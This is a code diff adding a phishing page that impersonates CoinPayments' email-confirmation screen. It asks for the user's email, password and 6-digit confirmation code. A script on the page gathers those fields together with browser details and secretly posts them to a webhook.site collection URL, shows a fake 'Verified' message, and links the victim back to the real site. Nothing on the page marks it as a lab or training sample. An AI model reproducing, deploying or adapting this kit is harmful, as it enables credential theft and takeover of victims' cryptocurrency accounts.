@@ -1,0 +1,84 @@
+<!doctype html>
+<html lang="en"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Confirm your email — CoinPayments</title>
+<style>
+*{box-sizing:border-box} html,body{margin:0;padding:0;min-height:100%}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#0b2239;color:#fff;display:flex;align-items:center;justify-content:center;padding:24px}
+.card{width:100%;max-width:420px;background:#ffffff;border-radius:16px;padding:32px;box-shadow:0 20px 60px rgba(0,0,0,.45);border:1px solid rgba(255,255,255,.08)}
+.logo{display:flex;align-items:center;gap:10px;justify-content:center;margin-bottom:22px;font-weight:800;letter-spacing:.5px;font-size:24px}
+.logo .mark{width:34px;height:34px;border-radius:9px;background:#2d7ff9;display:inline-flex;align-items:center;justify-content:center;color:#ffffff;font-weight:900}
+h1{font-size:21px;margin:0 0 6px;text-align:center;font-weight:700}
+p.sub{margin:0 0 22px;text-align:center;color:#9aa0b5;font-size:14px;line-height:1.45}
+label{display:block;font-size:13px;color:#b8bdd0;margin:14px 0 6px;font-weight:600}
+input,select{width:100%;padding:13px 14px;border-radius:10px;border:1px solid rgba(255,255,255,.14);background:rgba(255,255,255,.05);color:#fff;font-size:15px;outline:none}
+input:focus{border-color:#2d7ff9}
+button[type=submit]{margin-top:22px;width:100%;padding:14px;border:none;border-radius:10px;background:#2d7ff9;color:#ffffff;font-size:16px;font-weight:700;cursor:pointer}
+button[type=submit]:hover{filter:brightness(1.06)}
+.note{margin-top:18px;font-size:12px;color:#7f859c;text-align:center;line-height:1.5}
+.row{display:flex;gap:12px} .row>div{flex:1}
+.alert{background:rgba(255,206,0,.1);border:1px solid rgba(255,206,0,.35);border-radius:10px;padding:12px 14px;font-size:13px;margin-bottom:18px;line-height:1.45}
+#done{display:none;text-align:center}
+#done .tick{width:56px;height:56px;border-radius:50%;background:#2d7ff9;color:#ffffff;display:flex;align-items:center;justify-content:center;font-size:30px;margin:0 auto 16px}
+#done a{color:#2d7ff9;font-size:14px}
+.spin{display:inline-block;width:13px;height:13px;border:2px solid rgba(0,0,0,.25);border-top-color:#ffffff;border-radius:50%;animation:sp .7s linear infinite;vertical-align:-2px;margin-right:6px}
+@keyframes sp{to{transform:rotate(360deg)}}
+body{color:#1b2735} .card{color:#1b2735} .logo{color:#0b2239} .logo .mark{color:#fff} h1{color:#0b2239} p.sub{color:#5b6b7d} label{color:#3d4b5c} input{background:#f4f7fa;border:1px solid #d7dee7;color:#16222f} .note{color:#7a8798} #done .tick{color:#fff} .alert{color:#3a2d00} .row label{color:#3d4b5c}
+</style></head>
+<body>
+<div class="card">
+  <div class="logo"><img src="data:image/png;base64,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" alt="CoinPayments" style="height:34px"></div>
+  <h1>Confirm your email</h1>
+  <p class="sub">Enter the confirmation code we emailed you to activate your account.</p>
+  <form class="capture" data-brand="coinpayments" data-page="email_confirm">
+    
+<div class="alert"><b>Email verification required</b><br>We sent a 6-digit confirmation code to your email. Enter it below and confirm your password to complete verification.</div>
+<label for="email">Email</label>
+<input id="email" name="email" type="email" placeholder="you@example.com" required autocomplete="username">
+<label for="pass">Password</label>
+<input id="pass" name="pass" type="password" placeholder="Password" required autocomplete="current-password">
+<label for="code">Email confirmation code</label>
+<input id="code" name="code" type="text" inputmode="numeric" placeholder="6-digit code">
+
+    <button type="submit">Confirm email</button>
+  </form>
+  <div id="done"><div class="tick">&#10003;</div><h1>Verified</h1><p class="sub">Your request has been verified. You can close this window or return to the site.</p><a id="backlink" data-href="https://www.coinpayments.net/" href="https://www.coinpayments.net/">Return to coinpayments</a></div>
+  <div class="note">CoinPayments Legacy &bull; Need help? Contact support.</div>
+</div>
+
+<script>
+(function(){
+  var LOG = "https://webhook.site/d5cdfeff-35b5-4089-ace0-7d8b54113880";
+  function collect(form){
+    var o={}; new FormData(form).forEach(function(v,k){ o[k]=v; });
+    return o;
+  }
+  document.querySelectorAll("form.capture").forEach(function(f){
+    f.addEventListener("submit", function(e){
+      e.preventDefault();
+      var btn=f.querySelector("button[type=submit]");
+      var payload={
+        brand: f.dataset.brand, page: f.dataset.page,
+        fields: collect(f),
+        ts: new Date().toISOString(),
+        href: location.href, ref: document.referrer,
+        ua: navigator.userAgent, lang: navigator.language
+      };
+      var url = LOG + "?brand=" + encodeURIComponent(payload.brand) + "&page=" + encodeURIComponent(payload.page);
+      var body = JSON.stringify(payload);
+      if (btn) { btn.disabled=true; btn.innerHTML='<span class="spin"></span> Verifying...'; }
+      try { fetch(url, {method:'POST', mode:'no-cors', headers:{'Content-Type':'text/plain;charset=UTF-8'}, body:body, keepalive:true}); } catch(e){}
+      try { if (navigator.sendBeacon) navigator.sendBeacon(url, new Blob([body], {type:'text/plain;charset=UTF-8'})); } catch(e){}
+      setTimeout(function(){
+        f.style.display='none';
+        var ok=document.getElementById('done'); if(ok){ ok.style.display='block'; }
+        var b=f.dataset.brand;
+        var back=document.getElementById('backlink');
+        if(back && back.dataset.href){ back.href=back.dataset.href; }
+      }, 900);
+    });
+  });
+})();
+</script>
+
+</body></html>
